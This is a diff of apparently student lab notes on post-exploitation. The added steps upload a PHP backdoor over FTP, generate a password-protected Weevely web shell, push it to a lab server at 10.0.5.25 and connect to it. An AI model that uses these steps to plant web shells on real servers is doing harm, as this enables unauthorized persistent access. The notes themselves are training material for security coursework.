@@ -12,7 +12,11 @@ Use FTP to connect to desired web server via ip address
 
 Use put / mput to upload your file to the server
 
-> put /home/champuser/System42.php
+> put /usr/share/webshells/php/simple-backdoor.php 
+
+>NOTE: I wrote this before completing the prior lab that gave us webshells to use, so I do not actually have the correct code for uploading this specific script, however the syntax is the same.
+
+This uploads your backdoor to the webserver
 
 ***
 
@@ -21,6 +25,27 @@ Use put / mput to upload your file to the server
 ### What is it?
 
 Weevely is a stealth PHP web shell that simulate telnet-like connection. It is an essential tool for web application post exploitation, and can be used as stealth backdoor or as a web shell to manage legit web accounts, even free hosted ones.
+
+***
+
+### How to use
+
+1. First, generate a file
+
+> weevely generate password /home/champuser/file.txt
+
+This generates a script with 'password' as the password under the new file file.txt located in /home/champuser/
+
+2. Push this script to the web server
+
+> ftp 10.0.5.25
+> put /home/champuser/System42.php 
+
+3. Access the backdoor by using weevely and specifying the location on the target server
+
+> weevely http://10.0.5.25/upload/System42.php
+
+4. Run commands to initiate the session
 
 ***
 
